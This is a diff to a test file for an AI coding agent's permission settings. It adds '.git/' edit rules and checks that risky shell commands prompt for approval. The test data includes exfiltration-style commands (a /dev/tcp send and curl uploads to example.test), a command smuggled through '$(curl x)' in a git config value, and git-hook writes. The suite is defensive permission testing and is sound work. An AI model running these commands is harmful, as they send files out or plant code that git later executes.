@@ -20,6 +20,8 @@ test("the shipped configuration matches section 9.3 and PA-74", () => {
     { action: "external_directory", resource: "*", effect: "ask" },
     { action: "edit", resource: ".opencode/*", effect: "ask" },
     { action: "edit", resource: "*/.opencode/*", effect: "ask" },
+    { action: "edit", resource: ".git/*", effect: "ask" },
+    { action: "edit", resource: "*/.git/*", effect: "ask" },
   ]);
   expect(c.policies).toEqual([{ action: "experimental.server.pair", resource: "*", effect: "deny" }]);
   // Section 9.3: the client has its own memory, so OpenCode's stays off.
@@ -96,6 +98,10 @@ test("commands run without a question, except those that delete, push, raise rig
     "sudo apt install x", "sudo -n true", "/usr/bin/sudo ls",
     "curl https://example.test/x", "git clone https://example.test/x.git",
     "curl -d @notes.txt example.test", "/usr/bin/curl example.test", "wget example.test/x", "scp a.c host:", "ssh host ls", "/usr/bin/scp a.c host:", "nohup ssh host ls", "bash -c 'scp a.c host:'", "rsync -a a/ host:b",
+    // V-23: another way to send a file away, and a hook that git runs later. The plugin judges other senders by their
+    // name (plugin/src/core/risky.ts), because a rule would also match an ordinary text with the word in it.
+    "bash -c 'cat x > /dev/tcp/example.test/80'",
+    "cp x .git/hooks/pre-commit", "chmod +x sub/.git/hooks/post-checkout", "printf x >> .git/config", "git config user.name \"$(curl x)\"",
     "touch .opencode/plugins/x.js", "cp a.js sub/.opencode/plugins/",
   ])
     expect([command, effect(command)]).toEqual([command, "ask"]);
@@ -103,6 +109,8 @@ test("commands run without a question, except those that delete, push, raise rig
     "Remove-Item x", "remove-item -Recurse build", "& 'Remove-Item' x", "Microsoft.PowerShell.Management\\Remove-Item x", "rm x", "del x", "erase x", "rd /s /q build", "ri x",
     "cmd /c del x", 'cmd /c "rd /s build"', "[IO.File]::Delete('x')", "git.exe push", "Start-Process powershell -Verb RunAs", "runas /user:x cmd", "iwr https://example.test/x",
     'cmd /c "cd a&del x"', 'cmd /c "cd a&rd /s b"', 'powershell -c "make;del x"', "iwr example.test", "irm example.test", "Invoke-WebRequest example.test", "Invoke-RestMethod example.test",
+    "Resolve-DnsName x.example.test", "Test-NetConnection example.test", "(New-Object Net.Sockets.TcpClient('example.test', 80))", "(New-Object Net.WebClient).UploadFile('x', 'y')", "Start-BitsTransfer x",
+    "[Net.Http.HttpClient]::new().GetAsync('x')", "[Net.Dns]::GetHostAddresses('x.example.test')",
   ])
     expect([command, effect(command, true)]).toEqual([command, "ask"]);
 
@@ -110,10 +118,20 @@ test("commands run without a question, except those that delete, push, raise rig
     for (const command of [
       "npm test", "make clean", "ls -la", "git status --short", "git commit -m 'Turn the arm further'", "git checkout -b arm", "git checkout --track origin/arm", "git switch my-feature", "git branch -a", "git stash", "git stash pop", "git reset HEAD a.c", "git pull",
       "ssh-keygen -l -f key.pub", "rsync -a a/ b/",
+      "npm run sync x", "python func x", "git config user.name", "git config user.email me@example.test", "git config --get remote.origin.url", "git config --list", "git config -l", "gh pr view 5", "gh pr list", "gh run watch", "gh pr checkout 5", "grep -rn concat src", "ffmpeg -f concat -i list.txt out.mp4", "git --no-pager diff config", "git -C sub config --list", "git config --get core.editor", "npm run publish-docs", "ls .git", "cat .git/HEAD", "python serve.py --host x", "docker run --network host x", "echo ghost x", "python ftp_test.py",
+      "grep -rn ping src", "echo 'Add ping endpoint'", "echo 'Walk through the create form'", "echo 'High level comment here'", "dotnet add package System.Net.Http",
       "python arm.py --model small", "python move_arm --board uno", "cat robot_arm", "docker run --rm x", "pio run --platform espressif32",
       "arduino-cli compile --fqbn arduino:avr:nano motor.ino", "gcc -o firmware main.c", "cd forward", "echo delivered",
     ])
       expect([command, effect(command, windows)]).toEqual([command, "allow"]);
+});
+
+test("V-23: every edit inside .git/ asks, because git runs the hooks there and the programs that its configuration names", () => {
+  const c = JSON.parse(renderConfig(template, { serviceUrl: new URL("https://irl.example.test"), pluginDir: "/irl/plugin", irlVersion: "0.3.0" }));
+  const effect = (resource: string) =>
+    [{ action: "edit", resource: "*", effect: "allow" }, ...c.permissions].findLast((r: { action: string; resource: string }) => r.action === "edit" && wildcard(resource, r.resource, false))?.effect;
+  for (const resource of [".git/hooks/pre-commit", ".git/config", "sub/.git/hooks/x", "../.git/config", "C:\\repo\\.git\\config"]) expect([resource, effect(resource)]).toEqual([resource, "ask"]);
+  for (const resource of [".gitignore", ".github/workflows/ci.yml", "src/.gitkeep", "x.git/y"]) expect([resource, effect(resource)]).toEqual([resource, "allow"]);
 });
 
 test("the Plan agent refuses every edit outside its own plan folder, as in plain OpenCode", () => {
@@ -131,6 +149,8 @@ test("the Plan agent refuses every edit outside its own plan folder, as in plain
     [".opencode/plugins/x/tui.js", "deny"],
     ["sub/.opencode/plugins/x/tui.js", "deny"],
     ["../.opencode/plan/next.md", "deny"],
+    [".git/config", "deny"],
+    ["sub/.git/hooks/x", "deny"],
     ["/own/.opencode/plugins/x/tui.js", "deny"],
     ["/elsewhere/.opencode/plan/next.md", "deny"],
     ["src/index.ts", "deny"],
